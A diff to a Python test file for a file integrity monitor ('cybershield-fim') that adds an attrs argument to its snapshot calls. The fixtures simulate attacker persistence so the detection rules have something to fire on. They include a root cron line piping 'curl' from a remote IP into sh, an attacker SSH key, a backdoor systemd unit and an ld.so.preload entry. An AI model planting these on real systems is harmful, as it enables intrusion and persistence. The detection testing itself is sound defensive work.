@@ -35,7 +35,7 @@ def _fire(lines):
 
 def test_changes_become_lines_that_raise_the_rules(tree):
     root, home, cron, sysd, targets = tree
-    old = cs.fim_snapshot(targets)
+    old = cs.fim_snapshot(targets, attrs=())
     with open(home / ".ssh" / "authorized_keys", "a") as f:
         f.write("ssh-rsa AAAAB3 attacker@evil\n")
     (cron / "update-check").write_text("* * * * * root curl -s http://203.0.113.9/x | sh\n")
@@ -43,7 +43,7 @@ def test_changes_become_lines_that_raise_the_rules(tree):
     os.symlink(str(sysd.parent / "backdoor.service"), str(sysd / "backdoor.service"))
     (root / "etc" / "ld.so.preload").write_text("/usr/lib/libx.so\n")
     (home / ".bash_history").write_text("")
-    lines = cs.fim_diff(old, cs.fim_snapshot(targets))
+    lines = cs.fim_diff(old, cs.fim_snapshot(targets, attrs=()))
     fired = dict(zip([l.split("cybershield-fim: ")[1].split(" path=")[1].split(" ")[0] for l in lines], _fire(lines)))
     assert fired[str(home / ".ssh" / "authorized_keys")] == "cs-lin-013"
     assert fired[str(cron / "update-check")] == "cs-lin-014"
@@ -55,11 +55,11 @@ def test_changes_become_lines_that_raise_the_rules(tree):
 
 def test_history_growth_is_not_reported_and_package_changes_are_marked(tree):
     root, home, cron, sysd, targets = tree
-    old = cs.fim_snapshot(targets)
+    old = cs.fim_snapshot(targets, attrs=())
     with open(home / ".bash_history", "a") as f:
         f.write("whoami\n")
     (cron / "apt-compat").write_text("# from a package\n")
-    lines = cs.fim_diff(old, cs.fim_snapshot(targets), package_context=True)
+    lines = cs.fim_diff(old, cs.fim_snapshot(targets, attrs=()), package_context=True)
     assert len(lines) == 1 and "context=package-manager" in lines[0]
     assert _fire(lines) == [None]                                  # packages do not alert
 
@@ -70,7 +70,7 @@ def test_monitor_records_a_baseline_first_then_reports(tree, tmp_path, monkeypat
     os.makedirs(tmp_path / "vault")
     log = tmp_path / "fim.log"
     monkeypatch.setattr(cs, "package_manager_active", lambda *a, **k: False)
-    mon = cs.FileIntegrityMonitor(cfg, str(log), targets)
+    mon = cs.FileIntegrityMonitor(cfg, str(log), targets, attrs=())
     assert mon.scan(force=True) == [] and "BASELINE files=3" in log.read_text()
     assert oct(os.stat(mon.baseline_path).st_mode & 0o777) == "0o600"
     (cron / "new").write_text("x")
